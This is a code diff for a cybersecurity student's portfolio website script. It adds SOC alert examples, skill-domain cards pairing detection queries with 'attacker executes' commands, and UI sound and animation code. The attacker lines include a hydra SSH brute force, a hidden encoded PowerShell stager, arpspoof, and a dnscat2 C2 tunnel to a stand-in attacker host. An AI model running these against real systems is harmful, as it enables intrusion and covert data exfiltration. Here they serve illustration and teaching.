@@ -1,16 +1,17 @@
 /**
- * Ebenezer Paul G — Editorial Cybersecurity Portfolio Core
- * Pure 2D High-Craft Interactive Engine (No 3D / Zero Dependencies)
+ * Ebenezer Paul G — Architectural 3D Cybersecurity Portfolio Engine
+ * Combines:
+ *  - Viki-Studio WebGL Bayer 4x4 Dither + Cell-Noise Flood + Volumetric Portrait Shader
+ *  - NiceUnderground Scramble-Decode Identity & Hold-to-Focus Choreography
+ *  - Live SOC Triage Feed, Attacker/Defender Lens, Slide-Over Dossiers, 27-Tool Search Matrix, ⌘K & Kali Shell
  */
 
 document.addEventListener('DOMContentLoaded', () => {
   const prefersReducedMotion = window.matchMedia?.('(prefers-reduced-motion: reduce)').matches ?? false;
-  const isCoarsePointer = window.matchMedia?.('(pointer: coarse)').matches ?? false;
   const isFinePointer = window.matchMedia?.('(pointer: fine)').matches ?? false;
-  const canHoverDesktop = !isCoarsePointer;
 
   // =========================================================================
-  // 1. Portfolio Data (Single Source of Truth)
+  // 1. Portfolio Data
   // =========================================================================
   const PROFILE = {
     name: 'Ebenezer Paul G',
@@ -28,80 +29,150 @@ document.addEventListener('DOMContentLoaded', () => {
     availability: 'Available for Internships & Security Analyst Roles',
   };
 
+  const SOC_EVENTS = [
+    {
+      sev: 'HIGH',
+      cls: 'high',
+      msg: 'Sysmon ID 1: powershell.exe -EncodedCommand JABz...',
+      time: '00:14s',
+      verdict:
+        'TRUE POSITIVE ESCALATION [MITRE T1059.001]: Decode Base64 payload, correlate parent process (winword/cmd), inspect Sysmon Event ID 3 outbound socket, and isolate endpoint if C2 confirmed.',
+    },
+    {
+      sev: 'MED',
+      cls: 'med',
+      msg: 'auth.log: 48 failed sshd attempts from 185.220.101.x -> Accepted publickey?',
+      time: '00:29s',
+      verdict:
+        'TRIAGE PIVOT [MITRE T1110]: Automated scanner noise if zero Event 4624/Accepted follows. Escalate immediately if single success appears from same ASN within +/-15m.',
+    },
+    {
+      sev: 'MED',
+      cls: 'med',
+      msg: 'Suricata ET SCAN: Sequential SYN sweep across top 100 ports (-sS -T4)',
+      time: '00:41s',
+      verdict:
+        'RECON DETECTED [MITRE T1046]: Correlate source IP against authorized vulnerability scan schedule; block at UFW/perimeter if external.',
+    },
+    {
+      sev: 'HIGH',
+      cls: 'high',
+      msg: 'tshark DNS: 60s +/-2s periodic TXT queries to high-entropy hex subdomain',
+      time: '00:58s',
+      verdict:
+        'C2 BEACONING SUSPECT [MITRE T1071.004]: Regular inter-arrival jitter + base32/hex subdomain entropy indicates DNS tunneling. Extract full PCAP conversation and check host process.',
+    },
+    {
+      sev: 'LOW',
+      cls: 'low',
+      msg: 'Wazuh FIM: /etc/ssh/sshd_config checksum verified (PermitRootLogin no)',
+      time: '01:12s',
+      verdict:
+        'BASELINE HEALTHY: CIS Linux hardening control intact. No unauthorized privilege escalation or persistence modification.',
+    },
+  ];
+
   const DOMAINS_DETAIL = [
     {
       code: 'DOMAIN 01 // BLUE TEAM OPS',
-      badge: 'PRIMARY TRACK',
       title: 'SOC & Threat Monitoring',
       summary:
-        'Ingesting Linux auth logs and Windows Sysmon streams into Wazuh and Splunk to separate automated noise from real credential stuffing, encoded PowerShell execution, and persistence hooks.',
+        'Ingesting Linux auth logs and Windows Sysmon telemetry into Wazuh and Splunk to separate noisy scanner traffic from genuine credential compromise and persistence.',
+      defenderLabel: 'WHAT THE ANALYST DETECTS (SIEM / SYSMON)',
+      defenderTrace:
+        'index=security (EventCode=4625 OR EventCode=4624)\n| stats count(eval(EventCode=4625)) as fails, count(eval(EventCode=4624)) as ok by src_ip\n| where fails > 20 AND ok > 0\n// Pivot -> Sysmon Event ID 1 (ProcessCreate) + ID 3 (NetworkConnect)',
+      attackerLabel: 'WHAT THE ATTACKER EXECUTES',
+      attackerTrace:
+        '$ hydra -L users.txt -P rockyou.txt ssh://10.10.10.42 -t 4\n$ powershell.exe -NoP -NonI -W Hidden -Enc <base64_stager>',
       signals: [
-        'Windows Event IDs 4624 / 4625 / 4688 & Sysmon 1 / 3',
-        'MITRE ATT&CK mapping & L1 escalation runbooks',
-        'SSH brute-force burst vs. successful ASN login pivots',
+        'Windows Event IDs 4624 / 4625 / 4688 & Sysmon 1 / 3 correlation',
+        'MITRE ATT&CK technique tagging & L1 containment runbooks',
+        'SSH auth.log burst vs. successful ASN login pivots',
       ],
-      tools: ['Wazuh', 'Splunk', 'Sysmon', 'Suricata'],
+      tools: ['Wazuh', 'Splunk', 'Sysmon', 'Suricata', 'Linux Logs'],
     },
     {
       code: 'DOMAIN 02 // PACKET WIRE',
-      badge: 'TRAFFIC FORENSICS',
       title: 'Network & Wi-Fi Security',
       summary:
-        'Dissecting raw PCAPs and live interface streams to isolate DNS tunneling entropy, periodic C2 callbacks, ARP spoofing bursts, and wireless exposure across segmented lab subnets.',
+        'Inspecting raw PCAPs and live wire traffic to expose DNS tunneling entropy, periodic C2 callbacks, ARP spoofing bursts, and strict firewall posture.',
+      defenderLabel: 'WHAT THE ANALYST DETECTS (TSHARK / SURICATA)',
+      defenderTrace:
+        '$ tshark -r capture.pcap -Y "dns.flags.response == 0" -T fields -e frame.time_relative -e ip.src -e dns.qry.name\n$ tshark -r capture.pcap -q -z conv,ip | head -n 20\n// Flag: periodic 60s +/- jitter + high-entropy subdomain labels',
+      attackerLabel: 'WHAT THE ATTACKER EXECUTES',
+      attackerTrace:
+        '$ arpspoof -i wlan0 -t 192.168.1.10 192.168.1.1\n$ dnscat2 --dns server=c2.attacker.tld --secret=key',
       signals: [
         'Protocol hierarchy & endpoint conversation baselining',
-        'Inter-arrival beacon jitter & high-entropy DNS labels',
-        'UFW / iptables strict egress and service hardening',
+        'DNS inter-arrival beacon interval & TXT ratio analysis',
+        'UFW / iptables strict egress and service isolation',
       ],
       tools: ['Wireshark', 'tshark', 'Tcpdump', 'Suricata', 'Snort'],
     },
     {
       code: 'DOMAIN 03 // EXPOSURE AUDIT',
-      badge: 'ENUMERATION',
       title: 'VAPT & Enumeration',
       summary:
-        'Systematic host discovery, service/version fingerprinting, and controlled validation in isolated lab targets — connecting every offensive probe directly to its defensive log signature.',
+        'Controlled host discovery, service fingerprinting, and vulnerability validation in isolated lab targets — mapping every probe directly to IDS log signatures.',
+      defenderLabel: 'WHAT THE ANALYST DETECTS (IDS / FIREWALL LOGS)',
+      defenderTrace:
+        '$ tail -f /var/log/suricata/fast.log | grep -i "SCAN"\n[Alert] ET SCAN Nmap Scripting Engine User-Agent Detected\n[Alert] ET SCAN Potential SSH Scan OUTBOUND',
+      attackerLabel: 'WHAT THE ATTACKER EXECUTES',
+      attackerTrace:
+        '$ nmap -sS -sV -sC -Pn --top-ports 100 10.10.10.0/24\n$ masscan -p1-65535 10.10.10.0/24 --rate=1000',
       signals: [
-        'TCP half-open SYN scans (-sS) & NSE script enumeration',
-        'Service banner grabbing & misconfiguration validation',
-        'Actionable remediation paired with firewall rule tuning',
+        'TCP half-open SYN state & NSE script fingerprint recognition',
+        'Banner grabbing & misconfigured service exposure remediation',
+        'Bridging pentest enumeration directly to Sigma/Snort rules',
       ],
       tools: ['Nmap', 'Masscan', 'Netcat', 'Metasploit', 'Hydra'],
     },
     {
       code: 'DOMAIN 04 // INCIDENT RESPONSE',
-      badge: 'ARTIFACT TRIAGE',
       title: 'DFIR & Memory Forensics',
       summary:
-        'Reconstructing attacker timelines from packet captures, volatile RAM dumps, and disk artifacts to surface injected processes, suspicious network sockets, and persistence mechanisms.',
+        'Reconstructing incident timelines from volatile RAM dumps, disk artifacts, and packet streams to uncover injected processes and lateral movement.',
+      defenderLabel: 'WHAT THE ANALYST DETECTS (VOLATILITY / AUTOPSY)',
+      defenderTrace:
+        '$ vol -f memdump.raw windows.pstree\n$ vol -f memdump.raw windows.malfind\n$ vol -f memdump.raw windows.netscan\n// Isolate hollow processes, RWX regions & unbacked sockets',
+      attackerLabel: 'WHAT THE ATTACKER EXECUTES',
+      attackerTrace:
+        '// Reflective DLL injection into svchost.exe\n// Clearing Security.evtx -> leaves Event ID 1102 audit trail',
       signals: [
         'Volatile process tree, DLL & handle anomaly hunting',
-        'Disk timeline recovery & lateral movement carving',
-        'Structured IOC extraction with Python & CLI pipelines',
+        'Disk timeline artifact recovery & persistence carving',
+        'Structured IOC extraction scripts in Python',
       ],
       tools: ['Volatility', 'Autopsy', 'tshark', 'Python'],
     },
     {
       code: 'DOMAIN 05 // WEB APPSEC',
-      badge: 'OWASP TOP-10',
       title: 'Application Security',
       summary:
-        'Intercepting HTTP(S) traffic, replaying session/JWT flows, fuzzing hidden endpoints, and verifying injection or broken access control flaws alongside parameterized remediation.',
+        'Intercepting HTTP(S) traffic, replaying session/JWT flows, fuzzing endpoints, and validating OWASP Top-10 flaws with secure code fixes.',
+      defenderLabel: 'WHAT THE ANALYST DETECTS (WAF / APP LOGS)',
+      defenderTrace:
+        '// Burp / WAF anomaly signatures:\n401/403 spike -> sequential /api/v1/users/{id} IDOR probe\nSQLi payload attempt -> enforce parameterized prepared statements',
+      attackerLabel: 'WHAT THE ATTACKER EXECUTES',
+      attackerTrace:
+        '$ ffuf -u https://target.lab/FUZZ -w common.txt -mc 200,403\n$ sqlmap -u "https://target.lab/item?id=4" --batch --dbs',
       signals: [
-        'IDOR, broken auth & session token tampering verification',
+        'IDOR, broken auth & JWT/session tampering verification',
         'Targeted endpoint & parameter fuzzing workflows',
-        'Input validation & parameterized-query remediation notes',
+        'Input validation & parameterized-query remediation',
       ],
-      tools: ['Burp Suite', 'FFUF', 'Gobuster', 'SQLMap'],
+      tools: ['Burp Suite', 'FFUF', 'Gobuster', 'SQLMap', 'JavaScript'],
     },
   ];
 
   const LAB_PROJECTS = [
     {
       id: 'soc-siem-triage',
+      num: '01',
       title: 'SOC SIEM Alert Triage & Detection Lab',
       category: 'SOC / Blue Team',
       year: '2026',
+      pipeline: 'Linux Auth + Sysmon  →  Wazuh / Splunk  →  Correlation Rules  →  L1 Incident Notes',
       summary:
         'Simulated enterprise detection pipeline ingesting Linux auth logs and Windows Sysmon events into Wazuh/Splunk to surface brute-force bursts, encoded PowerShell, and persistence attempts.',
       highlights: [
@@ -113,9 +184,11 @@ document.addEventListener('DOMContentLoaded', () => {
     },
     {
       id: 'pcap-threat-hunt',
+      num: '02',
       title: 'PCAP Threat Hunting & Traffic Forensics',
       category: 'Network & DFIR',
       year: '2026',
+      pipeline: 'Raw PCAP Capture  →  tshark / Wireshark  →  Entropy & Jitter  →  IOC Timeline',
       summary:
         'Deep packet capture investigation workflow isolating anomalous DNS query entropy, periodic C2 beaconing intervals, and unencrypted credential leaks across multi-host captures.',
       highlights: [
@@ -127,9 +200,11 @@ document.addEventListener('DOMContentLoaded', () => {
     },
     {
       id: 'owasp-appsec-recon',
+      num: '03',
       title: 'OWASP Top-10 Web Recon & Interception Lab',
       category: 'AppSec / Offensive',
       year: '2026',
+      pipeline: 'Gobuster / FFUF  →  Burp Repeater  →  Auth / IDOR / SQLi  →  Patch Verification',
       summary:
         'Hands-on web security assessment environment focused on request tampering, broken access control (IDOR), SQL injection verification, and directory enumeration.',
       highlights: [
@@ -141,9 +216,11 @@ document.addEventListener('DOMContentLoaded', () => {
     },
     {
       id: 'kali-hyprland-workstation',
+      num: '04',
       title: 'Hardened Kali Hyprland + Dual-Boot Setup',
       category: 'System Hardening',
       year: '2026',
+      pipeline: 'Kali Wayland (Hyprland)  +  Windows 11 Dual-Boot  →  UFW / SSH Hygiene  →  Dotfiles',
       summary:
         'Daily-driver dual-boot security workstation running Kali Linux under the Hyprland Wayland compositor alongside Windows, tuned for fast keyboard-driven analysis and clean OS isolation.',
       highlights: [
@@ -158,7 +235,6 @@ document.addEventListener('DOMContentLoaded', () => {
   const SKILL_GROUPS = [
     {
       category: 'Network & Recon',
-      subtitle: 'Visibility from packet wire to open ports',
       items: [
         { name: 'Nmap', role: 'Host discovery, service & NSE script scanning' },
         { name: 'Wireshark', role: 'GUI deep packet inspection & stream carving' },
@@ -170,7 +246,6 @@ document.addEventListener('DOMContentLoaded', () => {
     },
     {
       category: 'SOC, Blue Team & DFIR',
-      subtitle: 'Detecting, triaging & investigating threats',
       items: [
         { name: 'Splunk', role: 'SPL log search, dashboards & alert correlation' },
         { name: 'Wazuh', role: 'Host-based telemetry, FIM & SIEM alerting' },
@@ -183,7 +258,6 @@ document.addEventListener('DOMContentLoaded', () => {
     },
     {
       category: 'Offensive & Web AppSec',
-      subtitle: 'Understanding attacker craft to build stronger defense',
       items: [
         { name: 'Burp Suite', role: 'HTTP(S) proxy, Repeater & auth flow auditing' },
         { name: 'Metasploit', role: 'Controlled vulnerability validation in lab targets' },
@@ -196,7 +270,6 @@ document.addEventListener('DOMContentLoaded', () => {
     },
     {
       category: 'Systems & Scripting',
-      subtitle: 'Automation, OS internals & tooling code',
       items: [
         { name: 'Kali Linux (Hyprland)', role: 'Primary Wayland tiling security environment' },
         { name: 'Windows', role: 'Dual-boot target testing & Sysmon/Event Log analysis' },
@@ -214,8 +287,8 @@ document.addEventListener('DOMContentLoaded', () => {
       id: 'dns-beaconing-pcap',
       code: '0x01 // PCAP FORENSICS',
       title: 'Anatomizing a Suspicious PCAP: DNS Beaconing vs Normal Traffic',
-      tag: 'Wireshark / tshark',
-      readTime: '3 min read',
+      readTime: '3 MIN READ',
+      excerpt: 'How to spot periodic C2 callbacks and high-entropy subdomain tunneling inside noisy enterprise captures.',
       content: [
         'When triaging an unfamiliar packet capture, jumping straight into raw TCP payloads causes tunnel vision. Start from protocol hierarchy and endpoint conversations to establish baseline traffic.',
         'Normal DNS traffic is bursty and tied to browser or OS service activity. Suspicious DNS tunneling or C2 beaconing reveals itself through consistent inter-arrival intervals (e.g., every 60s +/- jitter), unusually long hex/base32 subdomain labels, and high NXDOMAIN or TXT record ratios.',
@@ -230,8 +303,8 @@ document.addEventListener('DOMContentLoaded', () => {
       id: 'soc-triage-playbook',
       code: '0x02 // SOC PLAYBOOK',
       title: 'L1 Alert Triage: Separating Brute-Force Noise from Compromise',
-      tag: 'Splunk / Wazuh / Sysmon',
-      readTime: '4 min read',
+      readTime: '4 MIN READ',
+      excerpt: 'A practical 4-step decision tree for turning noisy failed-login alerts into confident true-positive escalations.',
       content: [
         'Every internet-facing SSH or RDP port attracts automated scanners. A spike in Event ID 4625 or /var/log/auth.log failures alone is rarely a crisis — the pivot happens when failures immediately precede a single successful login (Event ID 4624 / Accepted password) from the same ASN or subnet.',
         'Step 1: Verify source IP reputation and whether the target account is valid or disabled. Step 2: Check a +/-15 minute window for a successful auth or MFA prompt.',
@@ -246,8 +319,8 @@ document.addEventListener('DOMContentLoaded', () => {
       id: 'kali-hyprland-dualboot',
       code: '0x03 // WORKSTATION',
       title: 'Why I Run Kali Linux on Hyprland (With Windows Dual-Boot)',
-      tag: 'Kali / Hyprland / Windows',
-      readTime: '3 min read',
+      readTime: '3 MIN READ',
+      excerpt: 'Organizing a keyboard-first Wayland tiling environment for packet analysis, recon, and dual-OS lab testing.',
       content: [
         'During live lab investigations, overlapping floating windows slow you down. Hyprland’s dynamic tiling lets me keep Wireshark or Burp Suite on workspace 1, multi-pane tmux/Nmap terminals on workspace 2, and markdown incident notes on workspace 3 with instant keybind switching.',
         'Maintaining Windows on a separate dual-boot partition gives me hands-on familiarity with both sides of the enterprise landscape: Linux CLI tooling and native Windows Event Viewer, Sysmon telemetry, PowerShell behavior, and Registry artifacts.',
@@ -261,8 +334,8 @@ document.addEventListener('DOMContentLoaded', () => {
       id: 'nmap-firewall-logs',
       code: '0x04 // RECON & DETECTION',
       title: 'Nmap Scan Signatures: What Defenders Actually See in Logs',
-      tag: 'Nmap / Suricata / Snort',
-      readTime: '3 min read',
+      readTime: '3 MIN READ',
+      excerpt: 'Connecting offensive enumeration flags (-sS, -sV, -T4) directly to Suricata/Snort alert triggers.',
       content: [
         'Learning offensive tools makes you a sharper Blue Team analyst. Running default Nmap -sV or -T4 scans against a Suricata-monitored segment immediately illuminates how fast sequential SYN packets across high ports trip ET SCAN signatures.',
         'Understanding TCP half-open states, user-agent strings during NSE HTTP scripts, and timing templates bridges the gap between pentesting and SOC detection engineering.',
@@ -275,158 +348,133 @@ document.addEventListener('DOMContentLoaded', () => {
   ];
 
   // =========================================================================
-  // 2. Web Audio Synthesizer (Subtle UI SFX & Optional Midnight Lo-Fi Jazz)
+  // 2. Web Audio Synthesizer
   // =========================================================================
   class SoundEngine {
     constructor() {
       this.ctx = null;
-      this.masterGain = null;
+      this.master = null;
       this.jazzGain = null;
       this.sfxEnabled = !prefersReducedMotion;
       this.jazzEnabled = false;
       this.jazzTimer = null;
-      this.chordIndex = 0;
+      this.chordIdx = 0;
       this.unlocked = false;
     }
 
     unlock() {
       this.unlocked = true;
-      if (this.ctx && this.ctx.state === 'suspended') {
-        this.ctx.resume().catch(() => {});
-      }
+      if (this.ctx?.state === 'suspended') this.ctx.resume().catch(() => {});
     }
 
-    ensureContext() {
+    ensure() {
       if (!this.unlocked) return null;
       if (!this.ctx) {
-        const AudioCtx = window.AudioContext || window.webkitAudioContext;
-        if (!AudioCtx) return null;
-        this.ctx = new AudioCtx();
-        this.masterGain = this.ctx.createGain();
-        this.masterGain.gain.value = 0.78;
-        this.masterGain.connect(this.ctx.destination);
-
+        const AC = window.AudioContext || window.webkitAudioContext;
+        if (!AC) return null;
+        this.ctx = new AC();
+        this.master = this.ctx.createGain();
+        this.master.gain.value = 0.72;
+        this.master.connect(this.ctx.destination);
         this.jazzGain = this.ctx.createGain();
-        this.jazzGain.gain.value = 0.085;
-        this.jazzGain.connect(this.masterGain);
+        this.jazzGain.gain.value = 0.08;
+        this.jazzGain.connect(this.master);
       }
-      if (this.ctx.state === 'suspended') {
-        this.ctx.resume().catch(() => {});
-      }
+      if (this.ctx.state === 'suspended') this.ctx.resume().catch(() => {});
       return this.ctx;
     }
 
     playHover() {
       if (!this.sfxEnabled) return;
-      const ctx = this.ensureContext();
-      if (!ctx || !this.masterGain) return;
-      const now = ctx.currentTime;
+      const ctx = this.ensure();
+      if (!ctx || !this.master) return;
+      const t = ctx.currentTime;
       const osc = ctx.createOscillator();
-      const gain = ctx.createGain();
+      const g = ctx.createGain();
       osc.type = 'sine';
-      osc.frequency.setValueAtTime(660, now);
-      osc.frequency.exponentialRampToValueAtTime(880, now + 0.045);
-      gain.gain.setValueAtTime(0.001, now);
-      gain.gain.linearRampToValueAtTime(0.024, now + 0.008);
-      gain.gain.exponentialRampToValueAtTime(0.0008, now + 0.055);
-      osc.connect(gain);
-      gain.connect(this.masterGain);
-      osc.start(now);
-      osc.stop(now + 0.06);
+      osc.frequency.setValueAtTime(640, t);
+      osc.frequency.exponentialRampToValueAtTime(860, t + 0.04);
+      g.gain.setValueAtTime(0.001, t);
+      g.gain.linearRampToValueAtTime(0.02, t + 0.008);
+      g.gain.exponentialRampToValueAtTime(0.0005, t + 0.05);
+      osc.connect(g);
+      g.connect(this.master);
+      osc.start(t);
+      osc.stop(t + 0.055);
     }
 
     playClick() {
       if (!this.sfxEnabled) return;
-      const ctx = this.ensureContext();
-      if (!ctx || !this.masterGain) return;
-      const now = ctx.currentTime;
+      const ctx = this.ensure();
+      if (!ctx || !this.master) return;
+      const t = ctx.currentTime;
       const osc = ctx.createOscillator();
-      const gain = ctx.createGain();
+      const g = ctx.createGain();
       osc.type = 'triangle';
-      osc.frequency.setValueAtTime(520, now);
-      osc.frequency.exponentialRampToValueAtTime(340, now + 0.055);
-      gain.gain.setValueAtTime(0.001, now);
-      gain.gain.linearRampToValueAtTime(0.052, now + 0.006);
-      gain.gain.exponentialRampToValueAtTime(0.0008, now + 0.072);
-      osc.connect(gain);
-      gain.connect(this.masterGain);
-      osc.start(now);
-      osc.stop(now + 0.078);
+      osc.frequency.setValueAtTime(480, t);
+      osc.frequency.exponentialRampToValueAtTime(300, t + 0.05);
+      g.gain.setValueAtTime(0.001, t);
+      g.gain.linearRampToValueAtTime(0.045, t + 0.006);
+      g.gain.exponentialRampToValueAtTime(0.0005, t + 0.065);
+      osc.connect(g);
+      g.connect(this.master);
+      osc.start(t);
+      osc.stop(t + 0.07);
     }
 
     playKeystroke() {
       if (!this.sfxEnabled) return;
-      const ctx = this.ensureContext();
-      if (!ctx || !this.masterGain) return;
-      const now = ctx.currentTime;
+      const ctx = this.ensure();
+      if (!ctx || !this.master) return;
+      const t = ctx.currentTime;
       const osc = ctx.createOscillator();
-      const gain = ctx.createGain();
+      const g = ctx.createGain();
       osc.type = 'sine';
-      osc.frequency.setValueAtTime(280 + Math.random() * 140, now);
-      osc.frequency.exponentialRampToValueAtTime(140, now + 0.025);
-      gain.gain.setValueAtTime(0.02, now);
-      gain.gain.exponentialRampToValueAtTime(0.0008, now + 0.03);
-      osc.connect(gain);
-      gain.connect(this.masterGain);
-      osc.start(now);
-      osc.stop(now + 0.034);
-    }
-
-    playDrawerToggle(open) {
-      if (!this.sfxEnabled) return;
-      const ctx = this.ensureContext();
-      if (!ctx || !this.masterGain) return;
-      const now = ctx.currentTime;
-      const freqs = open ? [392, 523.25, 659.25] : [659.25, 523.25, 392];
-      freqs.forEach((f, idx) => {
-        const osc = ctx.createOscillator();
-        const gain = ctx.createGain();
-        const t = now + idx * 0.035;
-        osc.type = 'sine';
-        osc.frequency.setValueAtTime(f, t);
-        gain.gain.setValueAtTime(0.001, t);
-        gain.gain.linearRampToValueAtTime(0.034, t + 0.01);
-        gain.gain.exponentialRampToValueAtTime(0.0008, t + 0.13);
-        osc.connect(gain);
-        gain.connect(this.masterGain);
-        osc.start(t);
-        osc.stop(t + 0.14);
-      });
+      osc.frequency.setValueAtTime(260 + Math.random() * 120, t);
+      osc.frequency.exponentialRampToValueAtTime(130, t + 0.022);
+      g.gain.setValueAtTime(0.018, t);
+      g.gain.exponentialRampToValueAtTime(0.0005, t + 0.028);
+      osc.connect(g);
+      g.connect(this.master);
+      osc.start(t);
+      osc.stop(t + 0.032);
     }
 
     startJazz() {
       this.unlock();
-      const ctx = this.ensureContext();
+      const ctx = this.ensure();
       if (!ctx || !this.jazzGain || this.jazzEnabled) return;
       this.jazzEnabled = true;
-
-      const progression = [
-        { bass: 87.31, notes: [174.61, 220.0, 261.63, 329.63, 392.0] },
-        { bass: 82.41, notes: [164.81, 196.0, 246.94, 293.66, 369.99] },
-        { bass: 73.42, notes: [146.83, 174.61, 220.0, 261.63, 329.63] },
-        { bass: 65.41, notes: [130.81, 164.81, 196.0, 246.94, 293.66] },
-        { bass: 116.54, notes: [174.61, 220.0, 293.66, 349.23] },
-        { bass: 110.0, notes: [138.59, 196.0, 261.63, 311.13] },
+      const prog = [
+        [174.61, 220.0, 261.63, 329.63],
+        [164.81, 196.0, 246.94, 293.66],
+        [146.83, 174.61, 220.0, 261.63],
+        [130.81, 164.81, 196.0, 246.94],
       ];
-
-      const playBar = () => {
+      const bar = () => {
         if (!this.jazzEnabled || !this.ctx || !this.jazzGain) return;
-        const now = this.ctx.currentTime;
-        const chord = progression[this.chordIndex % progression.length];
-        this.chordIndex++;
-
-        this.triggerBass(chord.bass, now, 1.9);
-        this.triggerBass(chord.bass * 1.498, now + 2.0, 1.15);
-        chord.notes.forEach((freq, i) => {
-          this.triggerRhodes(freq, now + i * 0.065, 3.15, 0.28);
+        const t = this.ctx.currentTime;
+        const notes = prog[this.chordIdx++ % prog.length];
+        notes.forEach((f, idx) => {
+          const osc = this.ctx.createOscillator();
+          const flt = this.ctx.createBiquadFilter();
+          const g = this.ctx.createGain();
+          osc.type = 'sine';
+          osc.frequency.setValueAtTime(f, t + idx * 0.07);
+          flt.type = 'lowpass';
+          flt.frequency.setValueAtTime(580, t);
+          g.gain.setValueAtTime(0.0001, t + idx * 0.07);
+          g.gain.linearRampToValueAtTime(0.06, t + idx * 0.07 + 0.09);
+          g.gain.exponentialRampToValueAtTime(0.0005, t + 2.9);
+          osc.connect(flt);
+          flt.connect(g);
+          g.connect(this.jazzGain);
+          osc.start(t + idx * 0.07);
+          osc.stop(t + 3.0);
         });
-        if (this.chordIndex % 2 === 0) {
-          this.triggerRhodes(chord.notes[chord.notes.length - 1] * 1.5, now + 1.65, 1.25, 0.14);
-        }
       };
-
-      playBar();
-      this.jazzTimer = window.setInterval(playBar, 3200);
+      bar();
+      this.jazzTimer = window.setInterval(bar, 3100);
     }
 
     stopJazz() {
@@ -436,821 +484,718 @@ document.addEventListener('DOMContentLoaded', () => {
         this.jazzTimer = null;
       }
     }
-
-    triggerRhodes(freq, startTime, duration, level) {
-      if (!this.ctx || !this.jazzGain) return;
-      const osc = this.ctx.createOscillator();
-      const filter = this.ctx.createBiquadFilter();
-      const gain = this.ctx.createGain();
-      osc.type = 'sine';
-      osc.frequency.setValueAtTime(freq, startTime);
-      filter.type = 'lowpass';
-      filter.frequency.setValueAtTime(640, startTime);
-      filter.frequency.exponentialRampToValueAtTime(280, startTime + duration);
-      gain.gain.setValueAtTime(0.0001, startTime);
-      gain.gain.linearRampToValueAtTime(level * 0.24, startTime + 0.08);
-      gain.gain.exponentialRampToValueAtTime(0.0005, startTime + duration);
-      osc.connect(filter);
-      filter.connect(gain);
-      gain.connect(this.jazzGain);
-      osc.start(startTime);
-      osc.stop(startTime + duration + 0.06);
-    }
-
-    triggerBass(freq, startTime, duration) {
-      if (!this.ctx || !this.jazzGain) return;
-      const osc = this.ctx.createOscillator();
-      const filter = this.ctx.createBiquadFilter();
-      const gain = this.ctx.createGain();
-      osc.type = 'sine';
-      osc.frequency.setValueAtTime(freq, startTime);
-      filter.type = 'lowpass';
-      filter.frequency.setValueAtTime(220, startTime);
-      gain.gain.setValueAtTime(0.0001, startTime);
-      gain.gain.linearRampToValueAtTime(0.28, startTime + 0.055);
-      gain.gain.exponentialRampToValueAtTime(0.0008, startTime + duration);
-      osc.connect(filter);
-      filter.connect(gain);
-      gain.connect(this.jazzGain);
-      osc.start(startTime);
-      osc.stop(startTime + duration + 0.05);
-    }
   }
 
   const soundEngine = new SoundEngine();
-  const unlockAudioOnce = () => {
+  const unlockOnce = () => {
     soundEngine.unlock();
-    window.removeEventListener('pointerdown', unlockAudioOnce);
-    window.removeEventListener('keydown', unlockAudioOnce);
+    window.removeEventListener('pointerdown', unlockOnce);
+    window.removeEventListener('keydown', unlockOnce);
   };
-  window.addEventListener('pointerdown', unlockAudioOnce, { passive: true });
-  window.addEventListener('keydown', unlockAudioOnce, { passive: true });
+  window.addEventListener('pointerdown', unlockOnce, { passive: true });
+  window.addEventListener('keydown', unlockOnce, { passive: true });
 
   // =========================================================================
-  // 3. Toast, Copy & Theme Helpers
+  // 3. NiceUnderground Text Scramble & Preloader Choreography
+  // =========================================================================
+  const SCRAMBLE_GLYPHS = 'ABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789/_#*+';
+
+  function scrambleReveal(el, targetText, durationMs = 900) {
+    if (!el) return;
+    if (prefersReducedMotion) {
+      el.textContent = targetText;
+      return;
+    }
+    const start = performance.now();
+    const len = targetText.length;
+    function frame(now) {
+      const progress = Math.min(1, (now - start) / durationMs);
+      const revealedCount = Math.floor(progress * len);
+      let out = '';
+      for (let i = 0; i < len; i++) {
+        const ch = targetText[i];
+        if (ch === ' ' || ch === '/' || ch === '.') {
+          out += ch;
+        } else if (i < revealedCount) {
+          out += ch;
+        } else {
+          out += SCRAMBLE_GLYPHS[Math.floor(Math.random() * SCRAMBLE_GLYPHS.length)];
+        }
+      }
+      el.textContent = out;
+      if (progress < 1) {
+        requestAnimationFrame(frame);
+      } else {
+        el.textContent = targetText;
+      }
+    }
+    requestAnimationFrame(frame);
+  }
+
+  // Bind scramble-on-hover elements
+  document.querySelectorAll('[data-scramble="true"]').forEach((el) => {
+    const targetSpan = el.querySelector('span:last-child') || el;
+    const orig = targetSpan.textContent.trim();
+    el.addEventListener('pointerenter', () => {
+      soundEngine.playHover();
+      scrambleReveal(targetSpan, orig, 340);
+    });
+  });
+
+  document.querySelectorAll('.arch-btn').forEach((btn) => {
+    const wrap = btn.querySelector('.scramble-wrap');
+    if (!wrap) return;
+    const orig = wrap.getAttribute('data-scramble-text') || wrap.textContent.trim();
+    btn.addEventListener('pointerenter', () => {
+      soundEngine.playHover();
+      scrambleReveal(wrap, orig, 380);
+    });
+  });
+
+  // Preloader 00% -> 100% then reveal Hero Name & Staggered Lines
+  const preloader = document.getElementById('preloader');
+  const preloaderPercent = document.getElementById('preloaderPercent');
+
+  function finishPreloader() {
+    if (preloader) preloader.classList.add('is-done');
+    document.body.classList.remove('is-preloading');
+    document.body.classList.add('is-ready');
+
+    document.querySelectorAll('[data-decode]').forEach((el, idx) => {
+      const target = el.getAttribute('data-decode') || el.textContent;
+      window.setTimeout(() => scrambleReveal(el, target, 680), idx * 90);
+    });
+  }
+
+  if (prefersReducedMotion) {
+    finishPreloader();
+  } else {
+    const preStart = performance.now();
+    const tickPre = (now) => {
+      const pct = Math.min(100, Math.floor(((now - preStart) / 380) * 100));
+      if (preloaderPercent) preloaderPercent.textContent = `${String(pct).padStart(2, '0')}%`;
+      if (pct < 100) {
+        requestAnimationFrame(tickPre);
+      } else {
+        finishPreloader();
+      }
+    };
+    requestAnimationFrame(tickPre);
+    window.setTimeout(() => {
+      if (document.body.classList.contains('is-preloading')) finishPreloader();
+    }, 650);
+  }
+
+  // Click name to re-run scramble decode
+  document.getElementById('mainId')?.addEventListener('click', () => {
+    soundEngine.playClick();
+    document.querySelectorAll('#mainId [data-decode]').forEach((el, idx) => {
+      const target = el.getAttribute('data-decode') || el.textContent;
+      window.setTimeout(() => scrambleReveal(el, target, 850), idx * 110);
+    });
+  });
+
+  // =========================================================================
+  // 4. Viki-Studio WebGL Portrait Shader (Bayer 4x4 + Flood + Volumetric 3D)
+  // =========================================================================
+  const portraitCanvas = document.getElementById('portraitCanvas');
